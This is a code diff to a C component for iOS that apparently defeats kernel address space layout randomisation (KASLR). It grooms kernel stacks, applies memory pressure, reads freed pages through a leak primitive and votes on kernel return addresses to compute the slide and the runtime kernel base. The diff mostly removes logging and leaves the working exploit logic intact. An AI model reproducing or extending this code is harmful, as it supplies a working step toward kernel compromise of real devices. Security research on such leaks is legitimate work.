@@ -25,7 +25,6 @@
 #include <mach/mach.h>
 #include <os/proc.h>
 #include <pthread.h>
-#include <stdarg.h>
 #include <stdint.h>
 #include <stdio.h>
 #include <stdlib.h>
@@ -37,35 +36,11 @@
 #include <sys/time.h>
 #include <unistd.h>
 
-#include "kaslr_log.h"
 #include "leak.h"
 
-static KSLideLogCallback g_log_callback;
-static void* g_log_context;
 static KSLideResult g_result;
 static char g_reason[160] = "not run";
 static int g_trigger_unavailable;
-
-int kslide_logf(int isError, const char* format, ...) {
-    char line[1024];
-    va_list ap;
-    va_start(ap, format);
-    int length = vsnprintf(line, sizeof line, format, ap);
-    va_end(ap);
-    FILE* stream = isError ? stderr : stdout;
-    (void)fputs(line, stream);
-    (void)fflush(stream);
-    if (g_log_callback) g_log_callback(g_log_context, line);
-    return length;
-}
-
-void kslide_log_perror(const char* label) {
-    kslide_logf(1, "%s: %s\n", label, strerror(errno));
-}
-
-#define printf(...) kslide_logf(0, __VA_ARGS__)
-#define fprintf(stream, ...) kslide_logf((stream) == stderr, __VA_ARGS__)
-#define perror(label) kslide_log_perror(label)
 
 #define KPAGE 16384u /* hw.pagesize and kern.stack_size both */
 #define KVA_MASK 0xFFFFFF0000000000ull
@@ -94,7 +69,7 @@ static const unsigned char* kc;
 static size_t kc_len, kc_map_len;
 static unsigned char* kc_map;
 static uint64_t te_vmaddr, te_size, te_fileoff, kern_base;
-static char kc_path[PATH_MAX], kc_uuid[40];
+static char kc_uuid[40];
 
 /* Set when no kernelcache for the running build could be loaded. The app then
  * reads freed pages without the slide instead of stopping. */
@@ -229,7 +204,6 @@ static int kc_try(const char* path) {
         kc_release();
         return -1;
     }
-    snprintf(kc_path, sizeof kc_path, "%s", path);
     return 0;
 }
 
@@ -283,7 +257,6 @@ static int is_call(uint32_t insn) {
 #define SLIDE_ALIGN 0x4000u
 #define NSLIDES (1u << 18)
 static uint32_t *ra_flat, *ra_off;
-static size_t ra_n;
 
 static int ra_build(void) {
     if (te_fileoff >= kc_len) return -1;
@@ -332,7 +305,6 @@ static int ra_build(void) {
     free(tmp);
     free(cnt);
     free(cur);
-    ra_n = k;
     return k == 0 ? -1 : 0;
 }
 
@@ -496,10 +468,6 @@ static size_t squeeze(void) {
     }
     sustain_stop = 0;
     sustain_live = !pthread_create(&sustain_tid, NULL, sustain_thread, NULL);
-    printf(
-        "[*] squeeze: %zu MB held, %zu MB target headroom, "
-        "%zu MB available\n",
-        (size_t)sq_n * (SQ_CHUNK >> 20), sq_app_margin >> 20, os_proc_available_memory() >> 20);
     return (size_t)sq_n * (SQ_CHUNK >> 20);
 }
 
@@ -528,10 +496,6 @@ static void squeeze_hold(void) {
             pthread_mutex_unlock(&sq_lock);
             avail = os_proc_available_memory();
         } while (avail < sq_app_margin / 2 && sq_n > 0 && released < SQ_EMERGENCY_RELEASE_CHUNKS);
-        printf(
-            "[*] squeeze: released %u MB under memory pressure, "
-            "%zu MB available\n",
-            (unsigned)released * (SQ_CHUNK >> 20), avail >> 20);
     } else if (avail > sq_app_margin + SQ_CHUNK && sq_n < sq_cap) {
         uint64_t* p = mmap(NULL, SQ_CHUNK, PROT_READ | PROT_WRITE, MAP_PRIVATE | MAP_ANON, -1, 0);
         if (p != MAP_FAILED) {
@@ -563,8 +527,7 @@ static void squeeze_release(void) {
 static pthread_mutex_t g_lock = PTHREAD_MUTEX_INITIALIZER;
 static uint32_t *votes, *seen;
 static size_t nseen;
-static uint64_t g_runs, g_pages, g_chainpages;
-static int g_ticks, g_parks;
+static uint64_t g_chainpages;
 
 /* Votes are additive over distinct words, so each disclosed low-32 word is
  * counted once however often it comes back. */
@@ -668,7 +631,6 @@ static void* harvest(void* v) {
         missed = 0;
         size_t n = (size_t)got;
         pthread_mutex_lock(&g_lock);
-        g_runs++;
         for (size_t lo = 0; lo < n; lo += KPAGE) {
             size_t hi = MIN(lo + KPAGE, n);
             int foreign = 0;
@@ -676,7 +638,6 @@ static void* harvest(void* v) {
             if (!foreign) continue;
             memset(pg, 0, KPAGE);
             memcpy(pg, buf + lo, hi - lo);
-            g_pages++;
             scan_page(pg);
         }
         pthread_mutex_unlock(&g_lock);
@@ -697,16 +658,12 @@ static int kslide_run(const char* kernelcachePath, const char* writableDirectory
         return 2;
     }
 
-    char machine[32] = "?", ver[32] = "?", build[32] = "?";
-    size_t l = sizeof ver;
-    sysctlbyname("kern.osproductversion", ver, &l, NULL, 0);
-    l = sizeof build;
+    char machine[32] = "?", build[32] = "?";
+    size_t l = sizeof build;
     sysctlbyname("kern.osversion", build, &l, NULL, 0);
     l = sizeof machine;
     sysctlbyname("hw.machine", machine, &l, NULL, 0);
     setvbuf(stdout, NULL, _IOLBF, 0);
-    printf("[*] iOS %s (%s), uid %d\n", ver, build, (int)getuid());
-
     kslide_kc_unusable = 0;
     if (kc_load(kernelcachePath)) {
         kslide_kc_unusable = 1;
@@ -722,23 +679,16 @@ static int kslide_run(const char* kernelcachePath, const char* writableDirectory
         kslide_kc_unusable = 1;
         return 2;
     }
-    printf("[*] exact machine/build offsets selected\n");
     KVA_BAND = kern_base & KVA_MASK;
     /* main can run more than once in a process (the app's Run button) */
     free(votes);
     free(seen);
     nseen = 0;
     g_stop = 0;
-    g_runs = g_pages = g_chainpages = 0;
-    g_ticks = g_parks = 0;
+    g_chainpages = 0;
     votes = calloc(NSLIDES, sizeof *votes);
     seen = calloc(SEEN_SZ, sizeof *seen);
     if (!votes || !seen) return 2;
-    printf(
-        "[*] kernelcache %s\n    com.apple.kernel %s (kern.uuid), %zu candidate "
-        "return addresses\n",
-        kc_path, kc_uuid, ra_n);
-
     int rc = leak_setup(writableDirectory);
     if (rc) {
         g_trigger_unavailable = 1;
@@ -758,21 +708,12 @@ static int kslide_run(const char* kernelcachePath, const char* writableDirectory
     double lavg[3] = {0}, plavg[3] = {0}, repulse = 0, last_tick = now();
     uint64_t chains_at_tick = 0;
     int have_lavg = getloadavg(plavg, 3) == 3;
-    printf("[*] tick source: %s\n", have_lavg ? "getloadavg" : "5 s timer (getloadavg refused)");
-    g_parks = 1;
     if (park_grow(PARK)) fprintf(stderr, "could not start the park threads\n");
     int park_n = PARK;
-    double held_s = kstack_park(park_n);
-    {
-        uint64_t mem = 0;
-        size_t ml = sizeof mem;
-        sysctlbyname("hw.memsize", &mem, &ml, NULL, 0);
-        printf("[*] memory: %llu MB RAM, %zu MB available to this app before jetsam\n", (unsigned long long)(mem >> 20), os_proc_available_memory() >> 20);
-    }
-    size_t held = squeeze();
-    printf("[*] groom: %.2fs: %d stacks parked for %.0f ms, %zu MB held\n", now() - t0, park_n, held_s * 1000, held);
+    kstack_park(park_n);
+    squeeze();
 
-    double last = t0, elapsed = 0;
+    double elapsed = 0;
     uint32_t best = 0, v1 = 0, v2 = 0;
     int fired = 0;
     while (!fired && g_stop != 2 && elapsed < budget) {
@@ -789,7 +730,6 @@ static int kslide_run(const char* kernelcachePath, const char* writableDirectory
         if (tick) {
             memcpy(plavg, lavg, sizeof lavg);
             last_tick = now();
-            g_ticks++;
             repulse = now() + 1.5;
             chains_at_tick = g_chainpages;
         }
@@ -804,24 +744,15 @@ static int kslide_run(const char* kernelcachePath, const char* writableDirectory
                 park_n = park_n * 2 > PARK_POOL ? PARK_POOL : park_n * 2;
                 park_grow(park_n);
                 kstack_park(park_n);
-                g_parks++;
             }
         }
         squeeze_hold();
         usleep(50 * 1000);
         pthread_mutex_lock(&g_lock);
         vote_top(&best, &v1, &v2);
-        uint64_t runs = g_runs, pages = g_pages, cp = g_chainpages;
         pthread_mutex_unlock(&g_lock);
         elapsed = now() - t0;
         fired = v1 >= MIN_VOTES && v1 >= 2 * v2;
-        if (fired || now() - last >= 2) {
-            printf(
-                "    %6.1fs  %llu %ss  %llu pages  %llu with a frame chain  "
-                "best 0x%llx, %u votes to %u  (%d ticks, %d parks)\n",
-                elapsed, (unsigned long long)runs, "read", (unsigned long long)pages, (unsigned long long)cp, (unsigned long long)best * SLIDE_ALIGN, v1, v2, g_ticks, g_parks);
-            last = now();
-        }
     }
     int failed = g_stop == 2;
     g_stop = 1;
@@ -834,18 +765,12 @@ static int kslide_run(const char* kernelcachePath, const char* writableDirectory
         return 2;
     }
     if (!fired) {
-        printf(
-            "\n[-] no slide after %.0f s: %llu pages, %llu with a frame chain, "
-            "best %u votes to %u\n",
-            elapsed, (unsigned long long)g_pages, (unsigned long long)g_chainpages, v1, v2);
         return 1;
     }
     uint64_t slide = (uint64_t)best * SLIDE_ALIGN;
     g_result.slide = slide;
     g_result.staticKernelBase = kern_base;
     g_result.runtimeKernelBase = kern_base + slide;
-    printf("\n[+] KASLR slide          0x%llx\n", (unsigned long long)slide);
-    printf("    kernel load address  0x%llx (com.apple.kernel)\n", (unsigned long long)(kern_base + slide));
     return 0;
 }
 
@@ -858,7 +783,6 @@ static void resolver_release(void) {
     ra_flat = NULL;
     free(ra_off);
     ra_off = NULL;
-    ra_n = 0;
     free(votes);
     votes = NULL;
     free(seen);
@@ -866,18 +790,14 @@ static void resolver_release(void) {
     nseen = 0;
 }
 
-KSLideStatus kslide_resolve(const char* kernelcachePath, const char* writableDirectory, unsigned timeoutSeconds, KSLideLogCallback callback, void* callbackContext, KSLideResult* result) {
+KSLideStatus kslide_resolve(const char* kernelcachePath, const char* writableDirectory, unsigned timeoutSeconds, KSLideResult* result) {
     memset(&g_result, 0, sizeof g_result);
     g_trigger_unavailable = 0;
     kslide_kc_unusable = 0;
-    g_log_callback = callback;
-    g_log_context = callbackContext;
     snprintf(g_reason, sizeof g_reason, "%s", "resolver did not complete");
 
     if (!kernelcachePath || !*kernelcachePath || !writableDirectory || !*writableDirectory || !result) {
         snprintf(g_reason, sizeof g_reason, "%s", "invalid resolver arguments");
-        g_log_callback = NULL;
-        g_log_context = NULL;
         return KSLideStatusError;
     }
     if (timeoutSeconds == 0) timeoutSeconds = 60;
@@ -902,8 +822,6 @@ KSLideStatus kslide_resolve(const char* kernelcachePath, const char* writableDir
         status = KSLideStatusError;
     }
     resolver_release();
-    g_log_callback = NULL;
-    g_log_context = NULL;
     return status;
 }
 
